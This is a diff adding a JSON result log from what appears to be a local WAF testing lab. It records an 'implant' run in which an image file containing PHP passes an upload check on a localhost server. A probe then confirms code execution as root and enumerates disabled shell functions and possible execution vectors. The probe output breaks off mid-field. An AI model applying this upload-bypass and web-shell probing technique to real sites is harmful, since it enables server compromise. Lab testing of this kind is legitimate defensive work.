@@ -1,0 +1,24 @@
+{
+ "mode": "implant",
+ "target": "http://127.0.0.1:8085",
+ "upload": "http://127.0.0.1:8085/upload.php?tier=2",
+ "steps": [
+  {
+   "step": "upload",
+   "status": 200,
+   "error": null,
+   "stored": "/data/waf-lab/webroot/uploads/605f0f35d479.jpg",
+   "body": "{\"ok\":true,\"tier\":2,\"stored\":\"\\/data\\/waf-lab\\/webroot\\/uploads\\/605f0f35d479.jpg\",\"why\":\"getimagesize 1x1 image\\/png\",\"bytes\":16240,\"has_php\":true}"
+  },
+  {
+   "step": "probe",
+   "url": "http://127.0.0.1:8085/uploads/605f0f35d479.jpg",
+   "level": 4,
+   "out": "{\"uid\":0,\"user\":\"root\",\"php\":\"8.4.28\",\"sapi\":\"cli-server\",\"os\":\"Linux\",\"uname\":\"Linux instabox-bot 6.18.60-instabox #1 SMP PREEMPT_DYNAMIC 2026-10-30 00:00:00 UTC x86_64\",\"cwd\":\"\\/\",\"self\":\"\\/data\\/waf-lab\\/webroot\\/uploads\\/605f0f35d479.jpg\",\"disabled\":[\"exec\",\"passthru\",\"shell_exec\",\"system\",\"proc_open\",\"popen\",\"pcntl_exec\",\"posix_kill\",\"proc_nice\"],\"open_basedir\":\"\\/data\\/waf-lab:\\/tmp\",\"vectors\":{\"proc_open\":false,\"popen\":false,\"shell_exec\":false,\"system\":false,\"passthru\":false,\"exec\":false,"
+  }
+ ],
+ "proof_level": 4,
+ "ok": true,
+ "ts": "2026-12-09T00:54:47Z",
+ "key_len": 64
+}
